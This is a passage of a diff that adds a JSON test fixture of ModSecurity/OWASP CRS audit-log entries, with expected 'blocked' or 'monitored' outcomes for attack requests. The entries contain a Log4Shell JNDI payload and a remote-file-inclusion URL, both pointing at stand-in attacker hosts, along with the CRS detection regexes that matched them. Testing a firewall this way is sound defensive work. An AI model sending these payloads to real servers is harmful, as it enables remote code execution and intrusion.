+     "Warning. Pattern match \"\\\\$\\\\s*\\\\{\\\\s*\\\\S[^\\\\{\\\\}]*\\\\}\" at ARGS:q. [file \"/www/server/modsec_waf/crs/current/rules/REQUEST-933-APPLICATION-ATTACK-PHP.conf\"] [line \"202\"] [id \"933135\"] [msg \"PHP Injection Attack: Variable Access Found\"] [data \"Matched Data: ${jndi:ldap://x.example/a} found within ARGS:q: ${jndi:ldap://x.example/a}\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-php\"] [tag \"platform-multi\"] [tag \"attack-injection-php\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-PHP\"] [tag \"capec/1000/152/242\"]",
+     "Warning. Pattern match \"(?i)(?:\\\\$|&dollar;?)(?:\\\\{|&l(?:brace|cub);?)(?:[^\\\\}]{0,15}(?:\\\\$|&dollar;?)(?:\\\\{|&l(?:brace|cub);?)|jndi|ctx)\" at REQUEST_LINE. [file \"/www/server/modsec_waf/crs/current/rules/REQUEST-944-APPLICATION-ATTACK-JAVA.conf\"] [line \"236\"] [id \"944150\"] [msg \"Potential Remote Command Execution: Log4j / Log4shell\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-java\"] [tag \"platform-multi\"] [tag \"attack-rce\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-JAVA\"] [tag \"capec/1000/152/137/6\"]",
+     "Warning. Pattern match \"(?i)(?:\\\\$|&dollar;?)(?:\\\\{|&l(?:brace|cub);?)(?:[^\\\\}]{0,15}(?:\\\\$|&dollar;?)(?:\\\\{|&l(?:brace|cub);?)|jndi|ctx)\" at ARGS:q. [file \"/www/server/modsec_waf/crs/current/rules/REQUEST-944-APPLICATION-ATTACK-JAVA.conf\"] [line \"236\"] [id \"944150\"] [msg \"Potential Remote Command Execution: Log4j / Log4shell\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-java\"] [tag \"platform-multi\"] [tag \"attack-rce\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-JAVA\"] [tag \"capec/1000/152/137/6\"]",
+     "Warning. Unconditional match in SecAction. [file \"/www/server/modsec_waf/crs/current/rules/RESPONSE-980-CORRELATION.conf\"] [line \"99\"] [id \"980170\"] [msg \"Anomaly Scores: (Inbound Scores: blocking=20, detection=20, per_pl=20-0-0-0, threshold=1000000) - (Outbound Scores: blocking=0, detection=0, per_pl=0-0-0-0, threshold=1000000) - (SQLI=0, XSS=0, RFI=0, LFI=0, RCE=15, PHPI=5, HTTP=0, SESS=0, COMBINED_SCORE=20)\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"reporting\"] [tag \"OWASP_CRS\"]"
+    ],
+    "error_messages": [
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Pattern match \"\\\\\\\\\\\\\\\\$(?:\\\\\\\\\\\\\\\\((?:[^\\\\\\\\\\\\\\\\)]+|\\\\\\\\\\\\\\\\([^\\\\\\\\\\\\\\\\)]+\\\\\\\\\\\\\\\\))\\\\\\\\\\\\\\\\)|\\\\\\\\\\\\\\\\{[^\\\\\\\\\\\\\\\\}]+\\\\\\\\\\\\\\\\}|\\\\\\\\\\\\\\\\[[^\\\\\\\\\\\\\\\\]]*\\\\\\\\\\\\\\\\])|[<>]\\\\\\\\\\\\\\\\([^\\\\\\\\\\\\\\\\)]+\\\\\\\\\\\\\\\\)|/[0-9A-Z_a-z]*\\\\\\\\\\\\\\\\[[^\\\\\\\\\\\\\\\\]]+\\\\\\\\\\\\\\\\]\" at ARGS:q. [file \"/www/server/modsec_waf/crs/current/rules/REQUEST-932-APPLICATION-ATTACK-RCE.conf\"] [line \"303\"] [id \"932130\"] [msg \"Remote Command Execution: Unix Shell Expression Found\"] [data \"Matched Data: ${jndi:ldap://x.example/a} found within ARGS:q: ${jndi:ldap://x.example/a}\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-shell\"] [tag \"platform-unix\"] [tag \"attack-rce\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-RCE\"] [tag \"capec/1000/152/248/88\"] [hostname \"second.example.org\"] [uri \"/\"] [unique_id \"axlem7j-HLVdlFyBcXKa1wAAAIs\"]",
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Pattern match \"\\\\\\\\\\\\\\\\$\\\\\\\\\\\\\\\\s*\\\\\\\\\\\\\\\\{\\\\\\\\\\\\\\\\s*\\\\\\\\\\\\\\\\S[^\\\\\\\\\\\\\\\\{\\\\\\\\\\\\\\\\}]*\\\\\\\\\\\\\\\\}\" at ARGS:q. [file \"/www/server/modsec_waf/crs/current/rules/REQUEST-933-APPLICATION-ATTACK-PHP.conf\"] [line \"202\"] [id \"933135\"] [msg \"PHP Injection Attack: Variable Access Found\"] [data \"Matched Data: ${jndi:ldap://x.example/a} found within ARGS:q: ${jndi:ldap://x.example/a}\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-php\"] [tag \"platform-multi\"] [tag \"attack-injection-php\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-PHP\"] [tag \"capec/1000/152/242\"] [hostname \"second.example.org\"] [uri \"/\"] [unique_id \"axlem7j-HLVdlFyBcXKa1wAAAIs\"]",
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Pattern match \"(?i)(?:\\\\\\\\\\\\\\\\$|&dollar;?)(?:\\\\\\\\\\\\\\\\{|&l(?:brace|cub);?)(?:[^\\\\\\\\\\\\\\\\}]{0,15}(?:\\\\\\\\\\\\\\\\$|&dollar;?)(?:\\\\\\\\\\\\\\\\{|&l(?:brace|cub);?)|jndi|ctx)\" at REQUEST_LINE. [file \"/www/server/modsec_waf/crs/current/rules/REQUEST-944-APPLICATION-ATTACK-JAVA.conf\"] [line \"236\"] [id \"944150\"] [msg \"Potential Remote Command Execution: Log4j / Log4shell\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-java\"] [tag \"platform-multi\"] [tag \"attack-rce\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-JAVA\"] [tag \"capec/1000/152/137/6\"] [hostname \"second.example.org\"] [uri \"/\"] [unique_id \"axlem7j-HLVdlFyBcXKa1wAAAIs\"]",
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Pattern match \"(?i)(?:\\\\\\\\\\\\\\\\$|&dollar;?)(?:\\\\\\\\\\\\\\\\{|&l(?:brace|cub);?)(?:[^\\\\\\\\\\\\\\\\}]{0,15}(?:\\\\\\\\\\\\\\\\$|&dollar;?)(?:\\\\\\\\\\\\\\\\{|&l(?:brace|cub);?)|jndi|ctx)\" at ARGS:q. [file \"/www/server/modsec_waf/crs/current/rules/REQUEST-944-APPLICATION-ATTACK-JAVA.conf\"] [line \"236\"] [id \"944150\"] [msg \"Potential Remote Command Execution: Log4j / Log4shell\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-java\"] [tag \"platform-multi\"] [tag \"attack-rce\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-JAVA\"] [tag \"capec/1000/152/137/6\"] [hostname \"second.example.org\"] [uri \"/\"] [unique_id \"axlem7j-HLVdlFyBcXKa1wAAAIs\"]",
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Unconditional match in SecAction. [file \"/www/server/modsec_waf/crs/current/rules/RESPONSE-980-CORRELATION.conf\"] [line \"99\"] [id \"980170\"] [msg \"Anomaly Scores: (Inbound Scores: blocking=20, detection=20, per_pl=20-0-0-0, threshold=1000000) - (Outbound Scores: blocking=0, detection=0, per_pl=0-0-0-0, threshold=1000000) - (SQLI=0, XSS=0, RFI=0, LFI=0, RCE=15, PHPI=5, HTTP=0, SESS=0, COMBINED_SCORE=20)\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"reporting\"] [tag \"OWASP_CRS\"] [hostname \"second.example.org\"] [uri \"/index.html\"] [unique_id \"axlem7j-HLVdlFyBcXKa1wAAAIs\"]"
+    ],
+    "producer": [
+     "ModSecurity for Apache/2.9.15 (http://www.modsecurity.org/)",
+     "OWASP_CRS/4.31.0"
+    ],
+    "server": "Apache",
+    "engine_mode": "ENABLED"
+   }
+  }
+ },
+ {
+  "expect_action": "blocked",
+  "expect_category": "Remote code execution",
+  "entry": {
+   "transaction": {
+    "time": "09/Dec/2026:13:58:51.610618 +0000",
+    "transaction_id": "axlem8gZrxXu92ERaZdCQQAAAAc",
+    "remote_address": "203.0.113.7",
+    "remote_port": 50843,
+    "local_address": "192.0.2.10",
+    "local_port": 80
+   },
+   "request": {
+    "request_line": "GET /index.php?q=%24%7Bjndi:ldap://x.example/a%7D HTTP/1.1",
+    "headers": {
+     "Host": "waftest.example.org",
+     "User-Agent": "curl/8.7.1",
+     "Accept": "*/*"
+    },
+    "body": ""
+   },
+   "response": {
+    "status": 403,
+    "headers": {
+     "Content-Length": "308",
+     "Connection": "close",
+     "Content-Type": "text/html; charset=iso-8859-1"
+    }
+   },
+   "audit_data": {
+    "messages": [
+     "Warning. Pattern match \"\\\\$(?:\\\\((?:[^\\\\)]+|\\\\([^\\\\)]+\\\\))\\\\)|\\\\{[^\\\\}]+\\\\}|\\\\[[^\\\\]]*\\\\])|[<>]\\\\([^\\\\)]+\\\\)|/[0-9A-Z_a-z]*\\\\[[^\\\\]]+\\\\]\" at ARGS:q. [file \"/www/server/modsec_waf/crs/current/rules/REQUEST-932-APPLICATION-ATTACK-RCE.conf\"] [line \"303\"] [id \"932130\"] [msg \"Remote Command Execution: Unix Shell Expression Found\"] [data \"Matched Data: ${jndi:ldap://x.example/a} found within ARGS:q: ${jndi:ldap://x.example/a}\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-shell\"] [tag \"platform-unix\"] [tag \"attack-rce\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-RCE\"] [tag \"capec/1000/152/248/88\"]",
+     "Warning. Pattern match \"\\\\$\\\\s*\\\\{\\\\s*\\\\S[^\\\\{\\\\}]*\\\\}\" at ARGS:q. [file \"/www/server/modsec_waf/crs/current/rules/REQUEST-933-APPLICATION-ATTACK-PHP.conf\"] [line \"202\"] [id \"933135\"] [msg \"PHP Injection Attack: Variable Access Found\"] [data \"Matched Data: ${jndi:ldap://x.example/a} found within ARGS:q: ${jndi:ldap://x.example/a}\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-php\"] [tag \"platform-multi\"] [tag \"attack-injection-php\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-PHP\"] [tag \"capec/1000/152/242\"]",
+     "Warning. Pattern match \"(?i)(?:\\\\$|&dollar;?)(?:\\\\{|&l(?:brace|cub);?)(?:[^\\\\}]{0,15}(?:\\\\$|&dollar;?)(?:\\\\{|&l(?:brace|cub);?)|jndi|ctx)\" at REQUEST_LINE. [file \"/www/server/modsec_waf/crs/current/rules/REQUEST-944-APPLICATION-ATTACK-JAVA.conf\"] [line \"236\"] [id \"944150\"] [msg \"Potential Remote Command Execution: Log4j / Log4shell\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-java\"] [tag \"platform-multi\"] [tag \"attack-rce\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-JAVA\"] [tag \"capec/1000/152/137/6\"]",
+     "Warning. Pattern match \"(?i)(?:\\\\$|&dollar;?)(?:\\\\{|&l(?:brace|cub);?)(?:[^\\\\}]{0,15}(?:\\\\$|&dollar;?)(?:\\\\{|&l(?:brace|cub);?)|jndi|ctx)\" at ARGS:q. [file \"/www/server/modsec_waf/crs/current/rules/REQUEST-944-APPLICATION-ATTACK-JAVA.conf\"] [line \"236\"] [id \"944150\"] [msg \"Potential Remote Command Execution: Log4j / Log4shell\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-java\"] [tag \"platform-multi\"] [tag \"attack-rce\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-JAVA\"] [tag \"capec/1000/152/137/6\"]",
+     "Access denied with code 403 (phase 2). Operator GE matched 5 at TX:blocking_inbound_anomaly_score. [file \"/www/server/modsec_waf/crs/current/rules/REQUEST-949-BLOCKING-EVALUATION.conf\"] [line \"233\"] [id \"949110\"] [msg \"Inbound Anomaly Score Exceeded (Total Score: 20)\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"anomaly-evaluation\"] [tag \"OWASP_CRS\"]",
+     "Warning. Unconditional match in SecAction. [file \"/www/server/modsec_waf/crs/current/rules/RESPONSE-980-CORRELATION.conf\"] [line \"99\"] [id \"980170\"] [msg \"Anomaly Scores: (Inbound Scores: blocking=20, detection=20, per_pl=20-0-0-0, threshold=5) - (Outbound Scores: blocking=0, detection=0, per_pl=0-0-0-0, threshold=4) - (SQLI=0, XSS=0, RFI=0, LFI=0, RCE=15, PHPI=5, HTTP=0, SESS=0, COMBINED_SCORE=20)\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"reporting\"] [tag \"OWASP_CRS\"]"
+    ],
+    "error_messages": [
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Pattern match \"\\\\\\\\\\\\\\\\$(?:\\\\\\\\\\\\\\\\((?:[^\\\\\\\\\\\\\\\\)]+|\\\\\\\\\\\\\\\\([^\\\\\\\\\\\\\\\\)]+\\\\\\\\\\\\\\\\))\\\\\\\\\\\\\\\\)|\\\\\\\\\\\\\\\\{[^\\\\\\\\\\\\\\\\}]+\\\\\\\\\\\\\\\\}|\\\\\\\\\\\\\\\\[[^\\\\\\\\\\\\\\\\]]*\\\\\\\\\\\\\\\\])|[<>]\\\\\\\\\\\\\\\\([^\\\\\\\\\\\\\\\\)]+\\\\\\\\\\\\\\\\)|/[0-9A-Z_a-z]*\\\\\\\\\\\\\\\\[[^\\\\\\\\\\\\\\\\]]+\\\\\\\\\\\\\\\\]\" at ARGS:q. [file \"/www/server/modsec_waf/crs/current/rules/REQUEST-932-APPLICATION-ATTACK-RCE.conf\"] [line \"303\"] [id \"932130\"] [msg \"Remote Command Execution: Unix Shell Expression Found\"] [data \"Matched Data: ${jndi:ldap://x.example/a} found within ARGS:q: ${jndi:ldap://x.example/a}\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-shell\"] [tag \"platform-unix\"] [tag \"attack-rce\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-RCE\"] [tag \"capec/1000/152/248/88\"] [hostname \"waftest.example.org\"] [uri \"/index.php\"] [unique_id \"axlem8gZrxXu92ERaZdCQQAAAAc\"]",
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Pattern match \"\\\\\\\\\\\\\\\\$\\\\\\\\\\\\\\\\s*\\\\\\\\\\\\\\\\{\\\\\\\\\\\\\\\\s*\\\\\\\\\\\\\\\\S[^\\\\\\\\\\\\\\\\{\\\\\\\\\\\\\\\\}]*\\\\\\\\\\\\\\\\}\" at ARGS:q. [file \"/www/server/modsec_waf/crs/current/rules/REQUEST-933-APPLICATION-ATTACK-PHP.conf\"] [line \"202\"] [id \"933135\"] [msg \"PHP Injection Attack: Variable Access Found\"] [data \"Matched Data: ${jndi:ldap://x.example/a} found within ARGS:q: ${jndi:ldap://x.example/a}\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-php\"] [tag \"platform-multi\"] [tag \"attack-injection-php\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-PHP\"] [tag \"capec/1000/152/242\"] [hostname \"waftest.example.org\"] [uri \"/index.php\"] [unique_id \"axlem8gZrxXu92ERaZdCQQAAAAc\"]",
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Pattern match \"(?i)(?:\\\\\\\\\\\\\\\\$|&dollar;?)(?:\\\\\\\\\\\\\\\\{|&l(?:brace|cub);?)(?:[^\\\\\\\\\\\\\\\\}]{0,15}(?:\\\\\\\\\\\\\\\\$|&dollar;?)(?:\\\\\\\\\\\\\\\\{|&l(?:brace|cub);?)|jndi|ctx)\" at REQUEST_LINE. [file \"/www/server/modsec_waf/crs/current/rules/REQUEST-944-APPLICATION-ATTACK-JAVA.conf\"] [line \"236\"] [id \"944150\"] [msg \"Potential Remote Command Execution: Log4j / Log4shell\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-java\"] [tag \"platform-multi\"] [tag \"attack-rce\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-JAVA\"] [tag \"capec/1000/152/137/6\"] [hostname \"waftest.example.org\"] [uri \"/index.php\"] [unique_id \"axlem8gZrxXu92ERaZdCQQAAAAc\"]",
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Pattern match \"(?i)(?:\\\\\\\\\\\\\\\\$|&dollar;?)(?:\\\\\\\\\\\\\\\\{|&l(?:brace|cub);?)(?:[^\\\\\\\\\\\\\\\\}]{0,15}(?:\\\\\\\\\\\\\\\\$|&dollar;?)(?:\\\\\\\\\\\\\\\\{|&l(?:brace|cub);?)|jndi|ctx)\" at ARGS:q. [file \"/www/server/modsec_waf/crs/current/rules/REQUEST-944-APPLICATION-ATTACK-JAVA.conf\"] [line \"236\"] [id \"944150\"] [msg \"Potential Remote Command Execution: Log4j / Log4shell\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-java\"] [tag \"platform-multi\"] [tag \"attack-rce\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-JAVA\"] [tag \"capec/1000/152/137/6\"] [hostname \"waftest.example.org\"] [uri \"/index.php\"] [unique_id \"axlem8gZrxXu92ERaZdCQQAAAAc\"]",
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Access denied with code 403 (phase 2). Operator GE matched 5 at TX:blocking_inbound_anomaly_score. [file \"/www/server/modsec_waf/crs/current/rules/REQUEST-949-BLOCKING-EVALUATION.conf\"] [line \"233\"] [id \"949110\"] [msg \"Inbound Anomaly Score Exceeded (Total Score: 20)\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"anomaly-evaluation\"] [tag \"OWASP_CRS\"] [hostname \"waftest.example.org\"] [uri \"/index.php\"] [unique_id \"axlem8gZrxXu92ERaZdCQQAAAAc\"]",
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Unconditional match in SecAction. [file \"/www/server/modsec_waf/crs/current/rules/RESPONSE-980-CORRELATION.conf\"] [line \"99\"] [id \"980170\"] [msg \"Anomaly Scores: (Inbound Scores: blocking=20, detection=20, per_pl=20-0-0-0, threshold=5) - (Outbound Scores: blocking=0, detection=0, per_pl=0-0-0-0, threshold=4) - (SQLI=0, XSS=0, RFI=0, LFI=0, RCE=15, PHPI=5, HTTP=0, SESS=0, COMBINED_SCORE=20)\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"reporting\"] [tag \"OWASP_CRS\"] [hostname \"waftest.example.org\"] [uri \"/index.php\"] [unique_id \"axlem8gZrxXu92ERaZdCQQAAAAc\"]"
+    ],
+    "action": {
+     "intercepted": true,
+     "phase": 2,
+     "message": "Operator GE matched 5 at TX:blocking_inbound_anomaly_score."
+    },
+    "handler": "proxy:unix:/tmp/php-cgi-83.sock|fcgi://localhost",
+    "producer": [
+     "ModSecurity for Apache/2.9.15 (http://www.modsecurity.org/)",
+     "OWASP_CRS/4.31.0"
+    ],
+    "server": "Apache",
+    "engine_mode": "ENABLED"
+   }
+  }
+ },
+ {
+  "expect_action": "monitored",
+  "expect_category": "Remote file inclusion",
+  "entry": {
+   "transaction": {
+    "time": "09/Dec/2026:13:58:51.273137 +0000",
+    "transaction_id": "axlem3tB7egShvCrHFH5MgAAAMY",
+    "remote_address": "203.0.113.7",
+    "remote_port": 50842,
+    "local_address": "192.0.2.10",
+    "local_port": 80
+   },
+   "request": {
+    "request_line": "GET /?u=http://evil.example/shell.txt? HTTP/1.1",
+    "headers": {
+     "Host": "second.example.org",
+     "User-Agent": "curl/8.7.1",
+     "Accept": "*/*"
+    },
+    "body": ""
+   },
+   "response": {
+    "status": 200,
+    "headers": {
+     "Upgrade": "h2",
+     "Connection": "Upgrade, close",
+     "Last-Modified": "Wed, 09 Dec 2026 13:28:58 GMT",
+     "ETag": "\"556-6623370fc0575\"",
+     "Accept-Ranges": "bytes",
+     "Content-Length": "1366",
+     "Vary": "Accept-Encoding",
+     "Content-Type": "text/html"
+    }
+   },
+   "audit_data": {
+    "messages": [
+     "Warning. Pattern match \"^(?i:file|ftps?|https?).*?\\\\?+$\" at ARGS:u. [file \"/www/server/modsec_waf/crs/current/rules/REQUEST-931-APPLICATION-ATTACK-RFI.conf\"] [line \"113\"] [id \"931120\"] [msg \"Possible Remote File Inclusion (RFI) Attack: URL Payload Used w/Trailing Question Mark Character (?)\"] [data \"Matched Data: http://evil.example/shell.txt? found within ARGS:u: http://evil.example/shell.txt?\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-multi\"] [tag \"platform-multi\"] [tag \"attack-rfi\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-RFI\"] [tag \"capec/1000/152/175/253\"]",
+     "Warning. Unconditional match in SecAction. [file \"/www/server/modsec_waf/crs/current/rules/RESPONSE-980-CORRELATION.conf\"] [line \"99\"] [id \"980170\"] [msg \"Anomaly Scores: (Inbound Scores: blocking=5, detection=5, per_pl=5-0-0-0, threshold=1000000) - (Outbound Scores: blocking=0, detection=0, per_pl=0-0-0-0, threshold=1000000) - (SQLI=0, XSS=0, RFI=5, LFI=0, RCE=0, PHPI=0, HTTP=0, SESS=0, COMBINED_SCORE=5)\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"reporting\"] [tag \"OWASP_CRS\"]"
+    ],
+    "error_messages": [
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Pattern match \"^(?i:file|ftps?|https?).*?\\\\\\\\\\\\\\\\?+$\" at ARGS:u. [file \"/www/server/modsec_waf/crs/current/rules/REQUEST-931-APPLICATION-ATTACK-RFI.conf\"] [line \"113\"] [id \"931120\"] [msg \"Possible Remote File Inclusion (RFI) Attack: URL Payload Used w/Trailing Question Mark Character (?)\"] [data \"Matched Data: http://evil.example/shell.txt? found within ARGS:u: http://evil.example/shell.txt?\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-multi\"] [tag \"platform-multi\"] [tag \"attack-rfi\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-RFI\"] [tag \"capec/1000/152/175/253\"] [hostname \"second.example.org\"] [uri \"/\"] [unique_id \"axlem3tB7egShvCrHFH5MgAAAMY\"]",
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Unconditional match in SecAction. [file \"/www/server/modsec_waf/crs/current/rules/RESPONSE-980-CORRELATION.conf\"] [line \"99\"] [id \"980170\"] [msg \"Anomaly Scores: (Inbound Scores: blocking=5, detection=5, per_pl=5-0-0-0, threshold=1000000) - (Outbound Scores: blocking=0, detection=0, per_pl=0-0-0-0, threshold=1000000) - (SQLI=0, XSS=0, RFI=5, LFI=0, RCE=0, PHPI=0, HTTP=0, SESS=0, COMBINED_SCORE=5)\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"reporting\"] [tag \"OWASP_CRS\"] [hostname \"second.example.org\"] [uri \"/index.html\"] [unique_id \"axlem3tB7egShvCrHFH5MgAAAMY\"]"
+    ],
+    "producer": [
+     "ModSecurity for Apache/2.9.15 (http://www.modsecurity.org/)",
+     "OWASP_CRS/4.31.0"
+    ],
+    "server": "Apache",
+    "engine_mode": "ENABLED"
+   }
+  }
+ },
+ {
+  "expect_action": "blocked",
+  "expect_category": "Remote file inclusion",
+  "entry": {
+   "transaction": {
+    "time": "09/Dec/2026:13:58:50.971271 +0000",
+    "transaction_id": "axlemrj-HLVdlFyBcXKa1gAAAIY",
+    "remote_address": "203.0.113.7",
+    "remote_port": 50841,
+    "local_address": "192.0.2.10",
+    "local_port": 80
+   },
+   "request": {
+    "request_line": "GET /index.php?u=http://evil.example/shell.txt? HTTP/1.1",
+    "headers": {
+     "Host": "waftest.example.org",
+     "User-Agent": "curl/8.7.1",
+     "Accept": "*/*"
+    },
+    "body": ""
+   },
+   "response": {
+    "status": 403,
+    "headers": {
+     "Content-Length": "308",
+     "Connection": "close",
+     "Content-Type": "text/html; charset=iso-8859-1"
+    }
+   },
+   "audit_data": {
+    "messages": [
+     "Warning. Pattern match \"^(?i:file|ftps?|https?).*?\\\\?+$\" at ARGS:u. [file \"/www/server/modsec_waf/crs/current/rules/REQUEST-931-APPLICATION-ATTACK-RFI.conf\"] [line \"113\"] [id \"931120\"] [msg \"Possible Remote File Inclusion (RFI) Attack: URL Payload Used w/Trailing Question Mark Character (?)\"] [data \"Matched Data: http://evil.example/shell.txt? found within ARGS:u: http://evil.example/shell.txt?\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-multi\"] [tag \"platform-multi\"] [tag \"attack-rfi\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-RFI\"] [tag \"capec/1000/152/175/253\"]",
+     "Access denied with code 403 (phase 2). Operator GE matched 5 at TX:blocking_inbound_anomaly_score. [file \"/www/server/modsec_waf/crs/current/rules/REQUEST-949-BLOCKING-EVALUATION.conf\"] [line \"233\"] [id \"949110\"] [msg \"Inbound Anomaly Score Exceeded (Total Score: 5)\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"anomaly-evaluation\"] [tag \"OWASP_CRS\"]",
+     "Warning. Unconditional match in SecAction. [file \"/www/server/modsec_waf/crs/current/rules/RESPONSE-980-CORRELATION.conf\"] [line \"99\"] [id \"980170\"] [msg \"Anomaly Scores: (Inbound Scores: blocking=5, detection=5, per_pl=5-0-0-0, threshold=5) - (Outbound Scores: blocking=0, detection=0, per_pl=0-0-0-0, threshold=4) - (SQLI=0, XSS=0, RFI=5, LFI=0, RCE=0, PHPI=0, HTTP=0, SESS=0, COMBINED_SCORE=5)\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"reporting\"] [tag \"OWASP_CRS\"]"
+    ],
+    "error_messages": [
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Pattern match \"^(?i:file|ftps?|https?).*?\\\\\\\\\\\\\\\\?+$\" at ARGS:u. [file \"/www/server/modsec_waf/crs/current/rules/REQUEST-931-APPLICATION-ATTACK-RFI.conf\"] [line \"113\"] [id \"931120\"] [msg \"Possible Remote File Inclusion (RFI) Attack: URL Payload Used w/Trailing Question Mark Character (?)\"] [data \"Matched Data: http://evil.example/shell.txt? found within ARGS:u: http://evil.example/shell.txt?\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-multi\"] [tag \"platform-multi\"] [tag \"attack-rfi\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-RFI\"] [tag \"capec/1000/152/175/253\"] [hostname \"waftest.example.org\"] [uri \"/index.php\"] [unique_id \"axlemrj-HLVdlFyBcXKa1gAAAIY\"]",
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Access denied with code 403 (phase 2). Operator GE matched 5 at TX:blocking_inbound_anomaly_score. [file \"/www/server/modsec_waf/crs/current/rules/REQUEST-949-BLOCKING-EVALUATION.conf\"] [line \"233\"] [id \"949110\"] [msg \"Inbound Anomaly Score Exceeded (Total Score: 5)\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"anomaly-evaluation\"] [tag \"OWASP_CRS\"] [hostname \"waftest.example.org\"] [uri \"/index.php\"] [unique_id \"axlemrj-HLVdlFyBcXKa1gAAAIY\"]",
